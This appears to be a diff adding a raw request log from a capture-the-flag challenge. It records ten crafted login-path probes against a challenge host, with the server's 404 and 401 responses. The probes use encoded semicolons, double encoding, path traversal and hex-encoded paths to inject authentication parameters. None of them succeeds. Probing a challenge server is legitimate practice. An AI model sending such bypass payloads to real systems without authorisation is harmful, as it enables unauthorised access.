@@ -1,0 +1,61 @@
+base=http://chal3.teagod.tech:34148
+
+/login%3Bname=auth%3Bhandler=component code=404 bytes=10
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 10
+not found 
+
+/login%253Bname=auth%253Bhandler=component code=404 bytes=10
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 10
+not found 
+
+/login/%2e%2e/login%3Bname=auth%3Bhandler=component code=404 bytes=10
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 10
+not found 
+
+/login%2fname=auth%3bhandler=component code=404 bytes=10
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 10
+not found 
+
+/%6c%6f%67%69%6e;name=auth;handler=component code=404 bytes=10
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 10
+not found 
+
+/%6c%6f%67%69%6e%3bname=auth%3bhandler=component code=404 bytes=10
+HTTP/1.0 404 Not Found
+Content-Type: text/plain; charset=utf-8
+Content-Length: 10
+not found 
+
+/login?file=/assets/manual.css;name=auth;handler=component code=401 bytes=30
+HTTP/1.0 401 Unauthorized
+Content-Type: text/plain; charset=utf-8
+Content-Length: 30
+login temporarily unavailable 
+
+/login?component=/assets/manual.css;name=auth;handler=component code=401 bytes=30
+HTTP/1.0 401 Unauthorized
+Content-Type: text/plain; charset=utf-8
+Content-Length: 30
+login temporarily unavailable 
+
+/login?auth=/assets/manual.css;name=auth;handler=component code=401 bytes=30
+HTTP/1.0 401 Unauthorized
+Content-Type: text/plain; charset=utf-8
+Content-Length: 30
+login temporarily unavailable 
+
+/login?loader=/assets/manual.css;name=auth;handler=component code=401 bytes=30
+HTTP/1.0 401 Unauthorized
+Content-Type: text/plain; charset=utf-8
+Content-Length: 30
+login temporarily unavailable 
